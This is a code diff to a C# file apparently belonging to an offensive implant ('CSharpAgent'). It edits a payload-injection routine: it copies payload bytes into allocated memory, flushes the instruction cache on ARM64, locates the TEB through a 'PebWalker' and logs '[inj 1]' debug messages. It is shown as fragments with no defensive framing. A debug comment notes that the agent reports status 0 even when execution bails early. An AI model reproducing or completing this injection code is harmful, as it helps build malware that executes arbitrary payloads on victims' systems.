@@ -31,8 +31,10 @@ namespace CSharpAgent
           
 #if DEBUG
             Diag.Show("[inj 1] arch", (isArm64 ? "ARM64" : IntPtr.Size == 8 ? "x86_64" : "i386") +
-                " — TEB stub "+ IntPtr.Size + " bytes, " + bytes.Length + " payload bytes");
+                " — TEB via PebWalker, " + bytes.Length + " payload bytes");
 #endif
+            if (tebAddress == IntPtr.Zero)
+                throw new InvalidOperationException("GetTebAddress failed — no executable memory for the TEB stub");
             IntPtr pMemory = IntPtr.Zero;
             UIntPtr regionSize = (UIntPtr)bytes.Length;
 
@@ -57,7 +59,7 @@ namespace CSharpAgent
             Marshal.Copy(bytes, 0, pMemory, bytes.Length);
 
             if (isArm64)
-               NativeImports.FlushInstructionCache(new IntPtr(-1), pMemory, (UIntPtr)bytes.Length);
+               k32.FlushInstructionCache(new IntPtr(-1), pMemory, (UIntPtr)bytes.Length);
 
             IntPtr parametersMemory = Marshal.AllocHGlobal(Marshal.SizeOf(typeof(Parameters)));
             Parameters parameters = new Parameters
@@ -86,11 +88,6 @@ namespace CSharpAgent
                 "(early bail on this box?); the reply reports status 0 anyway");
 #endif
             Marshal.FreeHGlobal(parametersMemory);
-        }
-
-        internal static IntPtr IntPtrAdd(IntPtr p0, int p1)
-        {
-            return new IntPtr((IntPtr.Size == 8 ? p0.ToInt64() : p0.ToInt32()) + p1);
         }
     }
 }
